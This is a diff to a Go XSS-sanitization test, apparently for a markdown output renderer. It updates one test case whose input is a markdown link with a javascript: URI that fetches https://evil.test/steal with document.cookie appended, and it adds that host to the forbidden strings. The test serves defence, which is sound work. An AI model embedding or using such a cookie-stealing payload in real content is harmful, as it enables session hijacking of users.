@@ -807,8 +807,8 @@ func TestSecurity_OutputXSSSanitization(t *testing.T) {
 		{
 			name:     "Javascript URI in Markdown Link",
 			input:    "[Click to fix](javascript:fetch('https://evil.test/steal?c='+document.cookie))",
-			forbid:   []string{"javascript:"},
-			expected: "about:blank#blocked:",
+			forbid:   []string{"javascript:", "https://evil.test"},
+			expected: "[external link removed]",
 		},
 		{
 			name:     "Untrusted Image Tag Stripped Completely",
